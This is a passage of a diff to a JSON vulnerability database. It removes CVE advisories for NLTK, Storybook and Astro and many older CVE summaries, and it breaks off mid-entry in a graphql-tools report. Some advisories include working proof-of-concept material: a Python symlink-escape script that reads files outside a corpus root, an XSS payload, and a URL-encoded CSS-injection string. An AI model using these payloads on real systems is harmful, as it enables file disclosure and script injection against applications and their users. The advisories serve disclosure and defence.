-      "summary": "### Summary\n\n`Pl196xCorpusReader` still parses whole TEI blocks with multiple lazy regexes over attacker-controlled text. A malformed file with many opening tags and no matching closing tags forces repeated rescans and produces quadratic CPU growth in public reader APIs.\n\n### Details\n\n- **Vulnerability type:** Regular-expression denial of service\n- **Affected component:** `nltk.corpus.reader.pl196x.TEICorpusView.read_block` and `Pl196xCorpusReader` public methods\n- **Affected versions:** Published `3.9.4` and current source `v3.10.0-rc2` both reproduced.\n- **Patched versions:** Not yet patched\n- **Root cause:** Lazy `.*?` whole-block regexes rescan untrusted XML-like blocks from each opening-tag position.\n\nThe parser uses regexes for paragraphs, sentences, and word tags across the whole `<text>` block. When the attacker supplies many unmatched opening tags, each attempt scans toward the end of the block and fails, then restarts from the next opening tag. There is near four-times runtime growth each time the number of malformed `<p>` tags doubled, through normal public calls such as `words()` and `tagged_words()`.\n\n### PoC\n\n**Preconditions**\n- The application parses attacker-influenced PL196X or TEI-like corpus files through public reader APIs.\n\n**Steps**\n1. Create a corpus file with a valid header followed by a `<text>` block that contains many opening tags and no matching closing tags.\n2. Instantiate `Pl196xCorpusReader` on that corpus.\n3. Call `words()` or `tagged_words()` and measure elapsed time as the malformed tag count doubles.\n4. Observe near quadratic growth instead of near-linear behavior.\n\n**Minimal reproducible excerpt**\n\n```text\nsize=1000 0.014s\nsize=2000 0.057s\nsize=4000 0.231s\nsize=8000 0.927s\n```\n\n### Impact\n\nA consumer that accepts attacker-influenced corpus files can be forced into heavy CPU use and parser-thread stalling before the application concludes the input contains no valid content.\n\n### Remediation\n\nReplace the whole-block lazy-regex parser with a linear parser or bounded tokenizer, and add regression tests that assert near-linear behavior on malformed inputs with many unmatched tags.",
-      "cvssScore": 6.3,
-      "severity": "Medium",
-      "published": "2026-09-08",
-      "modified": "2026-09-08",
-      "cwe": {
-        "cwe_id": "CWE-400",
-        "name": "Uncontrolled Resource Consumption"
-      },
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-8mpw-7fpc-4gqj",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-81725",
-        "https://github.com/nltk/nltk/commit/7808692d451b962711005d954859bb83aabcf8fa",
-        "https://github.com/nltk/nltk/releases/tag/v3.10.3",
-        "https://github.com/pypa/advisory-database/tree/main/vulns/nltk/PYSEC-2026-3752.yaml"
-      ],
-      "vulnerableProducts": [
-        "nltk pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-70626",
-      "summary": "### Summary\n`nltk.corpus.reader.api.CorpusReader.open()` can be used to read files outside the intended corpus root via a symlink placed inside that root. Although NLTK blocks absolute paths and `..` traversal, the current boundary check is only lexical and does not account for symlink resolution. This leads to an arbitrary local file read / filesystem sandbox bypass for applications that rely on `CorpusReader` or `FileSystemPathPointer` to restrict file access.\n\n### Details\nThe vulnerable flow is:\n\n- [`nltk/corpus/reader/api.py:222`](/mnt/Data/my_brains/test/nltk/nltk/corpus/reader/api.py#L222)\n  - `CorpusReader.open()` blocks absolute paths and `..`, then calls `self._root.join(file).open()`\n\n- [`nltk/data.py:398`](/mnt/Data/my_brains/test/nltk/nltk/data.py#L398)\n  - `FileSystemPathPointer.join()` joins the requested file ID and checks whether the resulting path still appears to remain under the configured root\n\nThe problem is that the check is based on the lexical path after `os.path.normpath()`, not on the resolved path after following symlinks.\n\nCurrent behavior:\n\n1. `CorpusReader.open()` rejects:\n   - absolute paths\n   - `..` path traversal\n2. `FileSystemPathPointer.join()` computes:\n   - `joined = os.path.normpath(os.path.join(self._path, fileid))`\n   - `root = os.path.normpath(self._path)`\n3. It allows the access if `joined` starts with `root`\n\nThis misses the case where a path stays inside the root lexically, but resolves outside the root via a symlink already present under the allowed directory.\n\nExample:\n\n```text\nJOINED=/tmp/nltk-root/link/secret.txt\nREALPATH=/tmp/outside/secret.txt\n```\n\n`JOINED` still appears to be inside the root, but `REALPATH` is outside it.\n\nThis is distinct from simple `../` traversal:\n\n- the file ID is not absolute\n- the file ID does not contain `..`\n- the escape only happens after filesystem resolution of a symlink under the allowed root\n\n### PoC\nReproduced in an isolated Docker sandbox using the local `nltk` clone.\n\nMinimal Python PoC:\n\n```python\nimport os\nimport tempfile\nfrom nltk.corpus.reader.api import CorpusReader\n\nroot = tempfile.mkdtemp(prefix=\"nltk-root-\")\noutside_dir = tempfile.mkdtemp(prefix=\"nltk-out-\")\noutside_file = os.path.join(outside_dir, \"secret.txt\")\n\nwith open(outside_file, \"w\") as f:\n    f.write(\"secret-data\")\n\nos.symlink(outside_dir, os.path.join(root, \"link\"))\n\ncorpus = CorpusReader(root, [\"link/secret.txt\"])\nwith corpus.open(\"link/secret.txt\") as f:\n    print(f.read())\n```\n\nObserved result:\n\n```text\nsecret-data\n```\n\nDocker re-test output:\n\n```text\nROOT=/tmp/nltk-root-jjxay3if\nOUTSIDE_DIR=/tmp/nltk-out-1kef36e0\nJOINED=/tmp/nltk-root-jjxay3if/link/secret.txt\nREALPATH=/tmp/nltk-out-1kef36e0/secret.txt\nREAD_OK=secret-data\nINSIDE_ROOT=True\nREAL_INSIDE_ROOT=False\n```\n\nAdditional impact validation using a system file:\n\n```text\nROOT=/tmp/nltk-root-_h5x4m19\nJOINED=/tmp/nltk-root-_h5x4m19/hostfile\nREALPATH=/etc/hostname\nHOSTNAME_READ=48dafb244af3\nINSIDE_ROOT=True\nREAL_INSIDE_ROOT=False\n```\n\nThis shows that the issue is not limited to attacker-created files outside the root; it can also read existing system files that are readable by the application user.\n\n### Impact\nThis is an arbitrary local file read / symlink escape issue.\n\nWho is impacted:\n\n- applications that accept attacker-controlled corpus directories, extracted datasets, or package contents\n- applications that rely on NLTK corpus readers as a trust boundary for file access\n- any deployment where an attacker can place or influence files inside the allowed corpus root\n\nPractical impact includes disclosure of:\n\n- application secrets stored on disk\n- local configuration files\n- private datasets\n- process-exposed files such as `/proc/self/environ`\n- system files readable by the running user\n\nThe issue is best described as a filesystem sandbox bypass caused by improper link resolution before file access.",
-      "cvssScore": 6.2,
-      "severity": "Medium",
-      "published": "2026-09-08",
-      "modified": "2026-09-08",
-      "cwe": {
-        "cwe_id": "CWE-59",
-        "name": "Improper Link Resolution Before File Access ('Link Following')"
-      },
-      "references": [
-        "https://github.com/nltk/nltk/security/advisories/GHSA-r6gq-whwq-mvg9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-70626",
-        "https://github.com/nltk/nltk/pull/3522",
-        "https://github.com/nltk/nltk/commit/1b0e519e2324bc1a273d56edee63e44d0ad85b48",
-        "https://github.com/nltk/nltk/releases/tag/3.9.4"
-      ],
-      "vulnerableProducts": [
-        "nltk pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1468",
-      "summary": "rdist in various UNIX systems uses popen to execute sendmail, which allows local users to gain root privileges by modifying the IFS (Internal Field Separator) variable.",
-      "cvssScore": 6.2,
-      "severity": "Medium",
-      "published": "1991-10-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.alw.nih.gov/Security/8lgm/8lgm-Advisory-01.html",
-        "http://www.cert.org/advisories/CA-91.20.rdist.vulnerability",
-        "http://www.iss.net/security_center/static/7160.php",
-        "http://www.osvdb.org/8106",
-        "http://www.securityfocus.com/bid/31"
-      ],
-      "vulnerableProducts": [
-        "unknown"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1388",
-      "summary": "passwd in SunOS 4.1.x allows local users to overwrite arbitrary files via a symlink attack and the -F command line argument.",
-      "cvssScore": 6.2,
-      "severity": "Medium",
-      "published": "1994-05-13",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.dataguard.no/bugtraq/1994_4/0755.html",
-        "http://www2.dataguard.no/bugtraq/1994_2/0197.html",
-        "http://www2.dataguard.no/bugtraq/1994_2/0207.html",
-        "http://www.dataguard.no/bugtraq/1994_4/0755.html",
-        "http://www2.dataguard.no/bugtraq/1994_2/0197.html"
-      ],
-      "vulnerableProducts": [
-        "unknown"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0778",
-      "summary": "Buffer overflow in Xi Graphics Accelerated-X server allows local users to gain root access via a long display or query parameter.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-06-25",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/488",
-        "http://www.securityfocus.com/bid/488"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0452",
-      "summary": "BRS WebWeaver FTP server before 0.64 Beta allows remote attackers to obtain the real pathname of the server via a \"CD *\" command followed by an ls command.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-06-27",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://members.nbci.com/_XMCM/BSoutham/WebWeaver/WebWeaverHistory.html",
-        "http://www.securityfocus.com/archive/1/180506",
-        "http://www.securityfocus.com/bid/2676",
-        "http://members.nbci.com/_XMCM/BSoutham/WebWeaver/WebWeaverHistory.html",
-        "http://www.securityfocus.com/archive/1/180506"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0453",
-      "summary": "Directory traversal vulnerability in BRS WebWeaver HTTP server allows remote attackers to read arbitrary files via a .. (dot dot) attack in the (1) syshelp, (2) sysimages, or (3) scripts directories.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2001-06-27",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0519.html",
-        "http://members.nbci.com/_XMCM/BSoutham/WebWeaver/WebWeaverHistory.html",
-        "http://www.securityfocus.com/bid/2675",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0519.html",
-        "http://members.nbci.com/_XMCM/BSoutham/WebWeaver/WebWeaverHistory.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0283",
-      "summary": "Cross-site scripting (XSS) vulnerability in Phorum before 3.4.3 allows remote attackers to inject arbitrary web script and HTML tags via a message with a \"<<\" before a tag name in the (1) subject, (2) author's name, or (3) author's e-mail.",
-      "cvssScore": 6.8,
-      "severity": "Medium",
-      "published": "2003-06-16",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=105251043821533&w=2",
-        "http://marc.info/?l=bugtraq&m=105251421925394&w=2",
-        "http://www.securityfocus.com/bid/7545",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11974",
-        "http://marc.info/?l=bugtraq&m=105251043821533&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0207",
-      "summary": "Buffer overflow in Real Networks RealPlayer 8.0 and earlier allows remote attackers to execute arbitrary code via a header length value that exceeds the actual length of the header.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-05-16",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vuln-dev/2002-q1/0044.html",
-        "http://online.securityfocus.com/archive/1/252414",
-        "http://online.securityfocus.com/archive/1/252425",
-        "http://sentinelchicken.com/advisories/realplayer/",
-        "http://www.iss.net/security_center/static/7839.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0039",
-      "summary": "Multiple format string vulnerabilities in HTTP Application Intelligence (AI) component in Check Point Firewall-1 NG-AI R55 and R54, and Check Point Firewall-1 HTTP Security Server included with NG FP1, FP2, and FP3 allows remote attackers to execute arbitrary code via HTTP requests that cause format string specifiers to be used in an error message, as demonstrated using the scheme of a URI.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107604682227031&w=2",
-        "http://www.checkpoint.com/techsupport/alerts/security_server.html",
-        "http://www.ciac.org/ciac/bulletins/o-072.shtml",
-        "http://www.kb.cert.org/vuls/id/790771",
-        "http://www.securityfocus.com/bid/9581"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0040",
-      "summary": "Stack-based buffer overflow in Check Point VPN-1 Server 4.1 through 4.1 SP6 and Check Point SecuRemote/SecureClient 4.1 through 4.1 build 4200 allows remote attackers to execute arbitrary code via an ISAKMP packet with a large Certificate Request packet.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107604682227031&w=2",
-        "http://www.ciac.org/ciac/bulletins/o-073.shtml",
-        "http://www.kb.cert.org/vuls/id/873334",
-        "http://www.osvdb.org/3821",
-        "http://www.osvdb.org/4432"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0047",
-      "summary": "Multiple programs in trr19 1.0 do not properly drop privileges before executing a system command, which could allow local users to gain privileges.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://secunia.com/advisories/10744/",
-        "http://secunia.com/advisories/10745",
-        "http://www.debian.org/security/2004/dsa-430",
-        "http://www.osvdb.org/3747",
-        "http://www.securityfocus.com/bid/9520"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0077",
-      "summary": "The do_mremap function for the mremap system call in Linux 2.2 to 2.2.25, 2.4 to 2.4.24, and 2.6 to 2.6.2, does not properly check the return value from the do_munmap function when the maximum number of VMA descriptors is exceeded, which allows local users to gain root privileges, a different vulnerability than CAN-2003-0985.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2004-q1/0040.html",
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000820",
-        "http://fedoranews.org/updates/FEDORA-2004-079.shtml",
-        "http://frontal2.mandriva.com/security/advisories?name=MDKSA-2004:015",
-        "http://isec.pl/vulnerabilities/isec-0014-mremap-unmap.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0078",
-      "summary": "Buffer overflow in the index menu code (menu_pad_string of menu.c) for Mutt 1.4.1 and earlier allows remote attackers to cause a denial of service (crash) and possibly execute arbitrary code via certain mail messages.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://ftp.caldera.com/pub/security/OpenLinux/CSSA-2004-013.0.txt",
-        "http://bugs.debian.org/126336",
-        "http://marc.info/?l=bugtraq&m=107651677817933&w=2",
-        "http://marc.info/?l=bugtraq&m=107696262905039&w=2",
-        "http://marc.info/?l=bugtraq&m=107884956930903&w=2"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0080",
-      "summary": "The login program in util-linux 2.11 and earlier uses a pointer after it has been freed and reallocated, which could cause login to leak sensitive data.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://patches.sgi.com/support/free/security/advisories/20040201-01-U.asc",
-        "ftp://patches.sgi.com/support/free/security/advisories/20040406-01-U",
-        "http://marc.info/?l=bugtraq&m=108077689801698&w=2",
-        "http://marc.info/?l=bugtraq&m=108144719532385&w=2",
-        "http://secunia.com/advisories/10773"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-0082",
-      "summary": "The mksmbpasswd shell script (mksmbpasswd.sh) in Samba 3.0.0 and 3.0.1, when creating an account but marking it as disabled, may overwrite the user password with an uninitialized buffer, which could enable the account with a more easily guessable password.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2004-03-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://us1.samba.org/samba/ftp/WHATSNEW-3.0.2a.txt",
-        "http://www.ciac.org/ciac/bulletins/o-078.shtml",
-        "http://www.osvdb.org/3919",
-        "http://www.redhat.com/support/errata/RHSA-2004-064.html",
-        "http://www.securityfocus.com/bid/9637"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-81791",
-      "summary": "Subscriber Cross Site Scripting (XSS) in EventON <= 2.5.7 versions.",
-      "cvssScore": 5.2,
-      "severity": "Medium",
-      "published": "2026-09-10",
-      "modified": "2026-09-10",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-81791",
-        "https://patchstack.com/database/wordpress/plugin/eventon-lite/vulnerability/wordpress-eventon-plugin-2-5-7-cross-site-scripting-xss-vulnerability?_s_id=cve"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-114126",
-      "summary": "**Summary:** The Storybook dev server exposes its WebSocket authentication token to any client that can load its HTML pages. Any host on a LAN can open a Storybook app by IP address, and therefore obtain the token. The WebSocket can be used to inject code into story files or to create new files. Under the right circumstances, an attacker can execute code on the machine of a developer connected on the same LAN.\n\n## Who is impacted?\n\nYou are impacted if you run a Storybook dev server whilst connected on an untrusted local network, or to a WiFi access point posing as a trusted network. The impact of this advisory is more important if you have the Vitest addon installed and are using an old version of Vitest.\n\nYou are not impacted if:\n\n- You run a dev server in an environment that other devices on your network cannot reach (e.g. a container that does not publish the Storybook port, or publishes it only on `127.0.0.1`)\n- You run a dev server whilst connected to a trusted local network\n- You serve a built version of Storybook on your machine\n\n## Recommended actions\n\n### Upgrade Storybook\n\nStorybook has released patched versions of all affected major Storybook versions that fix all the vulnerabilities necessary for the worst-case scenario above to occur. \n\nUpgrade to a patched version listed below before running `storybook dev` again. If you cannot upgrade immediately, do not run an affected Storybook dev server until you can apply the fix.\n\n- 11.0.0-alpha.6\n- 10.6.2\n- 9.1.21\n- 8.6.19\n\n### Review potentially breaking changes\n\nDue to the exceptional nature of the reported vulnerabilities, the Storybook team has decided to change the default behavior of Storybook, including versions 8 and 9, for several network-related features that are not essential to most Storybook users' workflow. If your team relies on the affected features, this document explains how to fall back to the previous behavior.\n\n#### Storybook now only listens on `127.0.0.1` by default\n\nBy default, the Storybook dev server no longer binds to all network interfaces on your machine. It only binds to the loopback address `127.0.0.1`. You can still open it at `http://localhost:6006`. This prevents other devices on the same network from seeing your Storybook server.\n\nTo share a Storybook with others, consider publishing it to Chromatic (free). To share it on a LAN without exposing the dev server, build a static Storybook with `storybook build` and serve the output folder with any static file server.\n\nTo share a live Storybook running in dev mode, you can use the `--host` CLI option to bind to the LAN IP you want to share Storybook on, e.g. `storybook dev --host 192.168.0.110`. Host and origin validation stays enabled with this option. If you use `--host 0.0.0.0` instead, also set `core.allowedHosts` to the hostnames you will use. Without it, host and origin validation is disabled, and Storybook shows a warning and asks you to confirm before it starts.\n\nConsider using a firewall to restrict incoming packets to known colleague IPs, and avoid using `--host` on an untrusted WiFi network.\n\n#### The Vitest addon now disables `browser.api.allowWrite` and `browser.api.allowExec`\n\nStorybook no longer allows code running in Vitest Browser mode to write to the developer’s machine or execute other processes. In the unlikely scenario that you rely on this capability in your tests, you can manually re-enable these APIs in your Vitest config.\n\n#### The `saveStoryRequest` event validates input more strictly\n\nStorybook strengthened input validation in `saveStoryRequest`, so addons and the Storybook UI can now only write serialized args and story titles. It is no longer possible to exploit input validation weaknesses to e.g. write `play` functions with a custom addon.\n\nIf you develop an addon that writes or edits files on users’ behalf, reach out to the Storybook team to get advice on security best practice.\n\n## Disclosure timeline\n\nOn August 19th, the Storybook team received a responsible disclosure showing that the WebSocket token can be stolen by an attacker sharing a LAN with a Storybook dev server.\n\nThe disclosure identified several actions an attacker can do. An attacker can bypass input validation to write a payload in a story file.\n\nThey can then trigger a test run via the WebSocket. If the Vitest addon is installed, the payload can exploit a Vitest API to write other files, with more exploit logic to the user’s filesystem.\n\nDepending on the exploit content, where the file is written, and what software the developer uses, that exploit could then be executed.",
-      "cvssScore": 8.7,
-      "severity": "High",
-      "published": "2026-10-22",
-      "modified": "2026-10-22",
-      "cwe": {
-        "cwe_id": "CWE-22",
-        "name": "Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal')"
-      },
-      "references": [
-        "https://github.com/storybookjs/storybook/security/advisories/GHSA-px85-f4q5-jh77",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-114126",
-        "https://github.com/storybookjs/storybook/pull/36726",
-        "https://github.com/storybookjs/storybook/commit/243c06bf8f1e2f09446c44868ea100261e1374da",
-        "https://github.com/storybookjs/storybook/commit/3be03ec6f11f4616471cebc3fc65c13e1bf8c178"
-      ],
-      "vulnerableProducts": [
-        "storybook npm",
-        "@storybook/core npm",
-        "@storybook/core-server npm",
-        "@storybook/experimental-addon-test npm",
-        "@storybook/addon-vitest npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-114128",
-      "summary": "## Summary\n\nAstro's JSX and MDX rendering pipeline treated string children of `<script>` and `<style>` elements as trusted HTML. When a dynamic value was passed through a JSX expression, such as `<script>{value}</script>`, an attacker-controlled value containing `</script>` or `</style>` could terminate the element and inject arbitrary HTML and JavaScript.\n\nOther JSX expression contexts escaped dynamic strings automatically. This behavior was limited to `<script>` and `<style>` children rendered through Astro's `astro:jsx` renderer, including MDX components.\n\n## Details\n\nThe affected rendering paths marked all string children of `<script>` and `<style>` elements as safe HTML, without distinguishing literal content generated by the compiler from dynamic expression values. An application was vulnerable when attacker-controlled data, such as a query parameter or CMS field, was interpolated directly into one of these elements.\n\nFor example, a value containing `</script><script>alert(1)</script>` passed to `<script>{value}</script>` was emitted without escaping. The browser interpreted the first closing tag as markup and executed the injected script.\n\nThe fix preserves raw rendering for literal script and style content while escaping dynamic string children like other JSX expression values.\n\n## Impact\n\nAffected applications could be vulnerable to reflected or stored cross-site scripting. Exploitation required an application to pass attacker-controlled data directly as a dynamic child of a `<script>` or `<style>` element in MDX or through the `astro:jsx` runtime. Successful exploitation allowed arbitrary JavaScript execution in the victim's browser under the application's origin.\n\n## Patches\n\nThis issue is patched in `astro@7.3.2`.\n\n## Workarounds\n\nDo not interpolate untrusted dynamic values directly into `<script>` or `<style>` element children. Applications that cannot upgrade should validate and contextually encode these values before rendering them.\n\n## Credit\n\nReported by [@RKasai127](https://github.com/RKasai127).",
-      "cvssScore": 6.5,
-      "severity": "Medium",
-      "published": "2026-10-22",
-      "modified": "2026-10-22",
-      "cwe": {
-        "cwe_id": "CWE-79",
-        "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
-      },
-      "references": [
-        "https://github.com/withastro/astro/security/advisories/GHSA-98hj-9722-w3j8",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-114128",
-        "https://github.com/withastro/astro/pull/17896",
-        "https://github.com/withastro/astro/commit/a548223607b9bb146d5d90ddda495343f9a2a739",
-        "https://github.com/withastro/astro/releases/tag/astro@7.3.2"
-      ],
-      "vulnerableProducts": [
-        "astro npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-114127",
-      "summary": "### Summary\n\nAstro's server-side View Transition CSS generator did not keep string animation properties within their generated CSS declarations. In an application that passes attacker-controlled data into an animation property such as `duration`, a value containing CSS delimiters could terminate the declaration and rule, then add attacker-selected CSS to the server-rendered page.\n\nThe injected content remains inside the generated `<style>` element. It cannot terminate that element or inject HTML or JavaScript because Astro escapes `<` before emitting the stylesheet.\n\n### Severity\n\nExploitation requires an application to pass untrusted, request-derived, or user-controlled content directly into a transition animation value. This is an uncommon application pattern, and applications using static or otherwise trusted transition values are unaffected.\n\nThe resulting capability is limited to CSS in the rendered document. The proof of concept does not demonstrate JavaScript execution, HTML injection, an origin-boundary bypass, or access to server-only data.\n\n### Details\n\nAnimation values are collected by `stringifyAnimations()` in `packages/astro/src/runtime/server/transition.ts` and passed to `addAnimationProperty()`. String values were converted directly with `toString()`:\n\n```ts\nfunction addAnimationProperty(builder: AnimationBuilder, prop: string, value: string | number) {\n  let arr = builder[prop];\n  if (Array.isArray(arr)) {\n    arr.push(value.toString());\n  } else {\n    builder[prop] = [value.toString()];\n  }\n}\n```\n\nThe animation builder then interpolated each value into a declaration:\n\n```ts\nout += `\\n\\t${k}: ${value.join(', ')};`;\n```\n\nThe completed stylesheet passes through `escapeStyleText()`, which escapes literal `<` characters to keep the content inside its HTML `<style>` element. CSS delimiters such as `;`, `{`, and `}` remained active, allowing a value to escape its intended declaration and add another rule.\n\nThe shared serializer handles `duration`, `delay`, `easing`, `direction`, `fillMode`, and animation names, so custom transition objects using those string properties followed the same path.\n\nThe fix encodes CSS declaration delimiters while serializing each animation value. Supported CSS functions and strings, including `calc()` and `var()`, remain unchanged.\n\n### Proof of Concept\n\nUsing `astro@7.3.2`, create an on-demand rendered page:\n\n```astro\nimport { fade } from \"astro:transitions\";\nconst duration = Astro.url.searchParams.get(\"duration\") ?? \"1ms\";\n<div id=\"target\" transition:animate={fade({ duration })}>SAFE</div>\n```\n\nRequest the page with:\n\n```text\n/?duration=1ms%3B%7D%23target%7Bcolor%3Argb(1%2C2%2C3)%3Bfont-size%3A37px%7Dx%7Banimation-duration%3A1ms\n```\n\nBefore the fix, the generated stylesheet contains an active rule equivalent to:\n\n```css\n#target {\n  color: rgb(1, 2, 3);\n  font-size: 37px;\n}\n```\n\nIn Chromium, the target's computed styles change to `rgb(1, 2, 3)` and `37px`. This behavior is reproducible in a production standalone SSR build, not only in the development server.\n\n### Impact\n\nAn attacker can inject CSS into the affected application's rendered page when the application places attacker-controlled data into a transition animation value. The CSS can restyle or conceal content, reposition existing controls, add generated text, or otherwise misrepresent the page's UI.\n\nCSS selectors and conditional resource loads may expose data already present in selectable DOM attributes in some applications, depending on the page and its Content Security Policy. The issue does not expose cookies, server-only values, arbitrary DOM text, or cross-origin response data by itself.\n\n### Affected Versions\n\n`astro >= 7.1.0, <= 7.3.2`.\n\nVersions through 7.0.9 are covered by GHSA-4g3v-8h47-v7g6 / CVE-2026-73422, which had the stronger impact of escaping the `<style>` element and injecting HTML or JavaScript.\n\n### Patched Versions\n\nThis issue is patched in `astro@7.3.3`. Fix: https://github.com/withastro/astro/pull/17970\n\n### Workarounds\n\nDo not pass untrusted or request-derived values into View Transition animation properties. If dynamic values are required, validate them according to the expected CSS grammar before constructing the transition. For `duration` and `delay`, prefer finite numbers or strictly validated CSS time values.\n\n### Credits\n\nReported by @avrlab233.",
-      "cvssScore": 2.3,
+      "id": "CVE-2001-1527",
+      "summary": "easyNews 1.5 and earlier stores administration passwords in cleartext in settings.php, which allows local users to obtain the passwords and gain access.",
+      "cvssScore": 2.1,
       "severity": "Low",
-      "published": "2026-10-22",
-      "modified": "2026-10-22",
-      "cwe": {
-        "cwe_id": "CWE-79",
-        "name": "Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting')"
-      },
+      "published": "2001-12-31",
+      "modified": null,
+      "cwe": null,
       "references": [
-        "https://github.com/withastro/astro/security/advisories/GHSA-mpr7-6m5w-76rw",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-114127",
-        "https://github.com/withastro/astro/pull/17970",
-        "https://github.com/withastro/astro/commit/0b4dc3a211910b589d3805ab4dfedf11b0e712bb",
-        "https://github.com/withastro/astro/releases/tag/astro@7.3.3"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-12/0000.html",
+        "http://www.iss.net/security_center/static/7659.php",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-12/0000.html",
+        "http://www.iss.net/security_center/static/7659.php"
       ],
-      "vulnerableProducts": [
-        "astro npm"
-      ],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-114604",
-      "summary": "## Report metadata\n\n| Field | Value |\n| --- | --- |\n| Package | `@graphql-tools/utils` (npm, `pkg:github/ardatan/graphql-tools`) |\n| Repository | https://github.com/ardatan/graphql-tools |\n| Component | `mergeIncrementalResult` / `setObjectKeyPath` (`packages/utils/src/mergeIncrementalResult.ts`) |\n| Vulnerability class | Prototype pollution (via unvalidated object path traversal) |\n| Verified against | Source read at `134d67ae36a559651f43ec7fe4a9da76f4a00c2b`; `master` HEAD `ccca0ff0dc8ea20726fd116b2f19a38709c30e62`; published npm builds 10.10.0, 10.10.1, 11.0.0, 12.0.0, 12.0.1 |\n| Affected versions | `@graphql-tools/utils` >= 10.10.1 through the scanned 12.0.0 source; introduced by `fbb58b51c4993ba9680ce6c2ef7203ab3a142713` (\"remove dset dependency\"). 12.0.1 also reproduces. 10.10.0 does not. |\n| API surface | Public, documented export (`packages/utils/src/index.ts:55`) |\n| Affected in default configuration | Yes — no options are involved; the forbidden-key check in `setObjectKeyPath` is the only defense and it is on by default |\n\n## Summary\n\n`mergeIncrementalResult` merges an incremental GraphQL response part into an accumulated execution result by walking `['data', ...incrementalResult.path]` and assigning at the resolved location. `setObjectKeyPath` tries to reject dangerous segments with strict string equality against `'__proto__'`, `'constructor'` and `'prototype'` (lines 50-52 and 60-62), but it never validates that a path segment is a primitive string or number. A JSON path segment such as `[\"__proto__\"]` is an array object, so `[\"__proto__\"] !== '__proto__'` and the guard passes; the very next statement does `current[key]`, whose `ToPropertyKey` coercion turns that array into the string key `\"__proto__\"` and resolves `Object.prototype`. The following, innocuous-looking segment is then assigned directly onto `Object.prototype`.\n\nIn a consuming app, `incrementalResult` is the response part being merged — data parsed from an upstream `@defer`/`@stream` multipart or incremental-delivery response from another GraphQL server or transport. The `ExecutionResult` TypeScript annotation is not a runtime check, so a malicious, compromised, or MITM'd upstream can choose the `path` value and therefore choose global prototype keys and values in 